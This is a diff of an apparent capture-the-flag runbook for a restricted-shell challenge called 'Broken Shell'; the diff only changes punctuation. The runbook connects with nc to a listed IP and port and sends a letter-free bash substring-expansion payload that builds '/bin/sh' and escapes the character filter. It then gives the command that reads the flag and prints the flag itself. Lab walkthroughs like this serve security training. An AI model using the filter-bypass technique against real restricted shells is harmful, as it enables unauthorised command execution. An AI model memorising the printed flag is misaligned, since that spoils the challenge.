@@ -1,4 +1,4 @@
-# Broken Shell — RUNBOOK.md
+# Broken Shell :  RUNBOOK.md
 ## Operational Guide
 
 ### Challenge Overview
@@ -21,12 +21,12 @@ The shell itself is `/home/restricted_user/broken_shell.sh` (accessible as `$0`)
 ### Key Insight
 The filter inspects the **raw input string**, not the result of expansion. Therefore any bash parameter expansion whose *syntax* contains only allowed characters is valid, even if it expands to text containing letters.
 
-The primitive is **substring expansion**: `${0:OFFSET:LENGTH}` extracts a slice of `$0`. Since `$0` = `/home/restricted_user/broken_shell.sh`, this yields every character of the script path — including letters — while the input remains letter-free.
+The primitive is **substring expansion**: `${0:OFFSET:LENGTH}` extracts a slice of `$0`. Since `$0` = `/home/restricted_user/broken_shell.sh`, this yields every character of the script path :  including letters :  while the input remains letter-free.
 
 ### Attack Strategy
 1. **Decode `$0`** by probing `${0:N:1}` for N = 0..14 (confirmed) and beyond to recover the full path.
 2. **Build `/bin/sh`** from characters extracted at known offsets in `$0`.
-3. **Spawn unrestricted shell** — `/bin/sh` bypasses the filter entirely (it does not re-run the script).
+3. **Spawn unrestricted shell** :  `/bin/sh` bypasses the filter entirely (it does not re-run the script).
 4. **Read the flag** at `/home/restricted_user/this_is_the_flag_gg`.
 
 ### File Locations
@@ -36,7 +36,7 @@ The primitive is **substring expansion**: `${0:OFFSET:LENGTH}` extracts a slice 
 
 ### Step-by-Step Execution
 
-**Step 1 — Connect and probe `$0`**
+**Step 1 :  Connect and probe `$0`**
 ```bash
 nc 154.57.164.75 32324
 ```
@@ -49,19 +49,19 @@ ${0:2:1}
 ```
 Observe the `command not found` / `Is a directory` errors to read each character. Alternatively, build `/bin/sh` directly using known offsets.
 
-**Step 2 — Spawn `/bin/sh`**
-Send this single line (input contains only digits, `:`, `{`, `}` — all allowed):
+**Step 2 :  Spawn `/bin/sh`**
+Send this single line (input contains only digits, `:`, `{`, `}` :  all allowed):
 ```
 ${0:0:1}${0:22:1}${0:11:1}${0:27:1}${0:0:1}${0:29:1}${0:30:1}
 ```
 This expands to `/bin/sh` and spawns a regular shell (prompt `$`).
 
-**Step 3 — Read the flag**
+**Step 3 :  Read the flag**
 ```
 cat /home/restricted_user/this_is_the_flag_gg
 ```
 
-**Step 4 — Verify the flag**
+**Step 4 :  Verify the flag**
 The flag is `HTB{?y0u?4r3?4?tru3?b45h?3xp3rt}`.
 
 ### Character Offsets in `$0`
@@ -118,10 +118,10 @@ The flag is `HTB{?y0u?4r3?4?tru3?b45h?3xp3rt}`.
 - Bash on the remote host (the restricted script uses bash parameter expansion)
 
 ### Troubleshooting
-- **`[-] Error: Command contains disallowed characters.`** — You included a letter in the input. Remove all A-Z/a-z and retry using only expansions.
-- **`/bin/sh: 0: can't access tty; job control turned off`** — Normal for non-interactive `/dev/tcp`/pipe usage; the shell still executes commands.
-- **Connection drops** — Reconnect and resend the `/bin/sh` line; the restricted script restarts each connection.
+- **`[-] Error: Command contains disallowed characters.`** :  You included a letter in the input. Remove all A-Z/a-z and retry using only expansions.
+- **`/bin/sh: 0: can't access tty; job control turned off`** :  Normal for non-interactive `/dev/tcp`/pipe usage; the shell still executes commands.
+- **Connection drops** :  Reconnect and resend the `/bin/sh` line; the restricted script restarts each connection.
 
 ### Notes
-- The flag file has a hint line on line 1 and the flag on line 2 — always `cat` the full file rather than reading only the first line.
+- The flag file has a hint line on line 1 and the flag on line 2 :  always `cat` the full file rather than reading only the first line.
 - The restricted script is owned by root and is not writable by `restricted_user`; the escape relies on spawning a new shell, not modifying the script.
